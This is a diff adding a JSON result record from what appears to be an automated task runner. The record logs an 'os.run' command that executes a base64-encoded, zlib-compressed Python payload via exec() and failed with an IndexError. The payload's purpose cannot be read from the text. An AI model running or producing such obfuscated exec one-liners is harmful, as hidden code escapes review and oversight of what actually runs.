@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-ig-dgx-sync-v3-band-003",
+  "replyTo": "task-20261202-ig-dgx-sync-v3-band-003",
+  "cmd": "os.run",
+  "ok": false,
+  "at": "2026-12-02T11:17:27.560830+00:00",
+  "result": {
+    "ok": false,
+    "exit_code": 1,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9j8FKxDAQhu99itySaLrdLoJSqRdlQS+CK3hYiqRtsgS2SZhJuvbtTRZxPXmZmX/mG+YfM3kHgWDsPbhBIRaj0gTcCZkWgTcFARUi2D/ECqJle6r15NWBClrOKSgAB1kgUoEBWOBJGCp0ShrkpLDJXH1e0CniII+q3dyum5u7tdAOJhnaA8glExkAeZrNqFwqvfGqqWknBumTG/XpYvAxtO8QFV9hGJMuZHu2TR+b6sXYiOVO2rF3X1VQGEqZjE/+hop6teb3/b/scFTSXuhibPdsERgnJntkcr9cJdvXpiv735KT9AExxFgC0h4US23Oqyqn82i5jNK/vCs8GBsYfXrebt9eP3ZU5BvzDyzmjI/EaDI/1JuOF985doY2')).decode())\n",
+    "stderr": "Traceback (most recent call last):\n  File \"<string>\", line 1, in <module>\n    exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9j8FKxDAQhu99itySaLrdLoJSqRdlQS+CK3hYiqRtsgS2SZhJuvbtTRZxPXmZmX/mG+YfM3kHgWDsPbhBIRaj0gTcCZkWgTcFARUi2D/ECqJle6r15NWBClrOKSgAB1kgUoEBWOBJGCp0ShrkpLDJXH1e0CniII+q3dyum5u7tdAOJhnaA8glExkAeZrNqFwqvfGqqWknBumTG/XpYvAxtO8QFV9hGJMuZHu2TR+b6sXYiOVO2rF3X1VQGEqZjE/+hop6teb3/b/scFTSXuhibPdsERgnJntkcr9cJdvXpiv735KT9AExxFgC0h4US23Oqyqn82i5jNK/vCs8GBsYfXrebt9eP3ZU5BvzDyzmjI/EaDI/1JuOF985doY2')).decode())\n    ~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<string>\", line 5, in <module>\n  File \"<string>\", line 5, in <genexpr>\nIndexError: index out of range\n",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-144727.log",
+    "duration_ms": 1938,
+    "success": false
+  }
+}
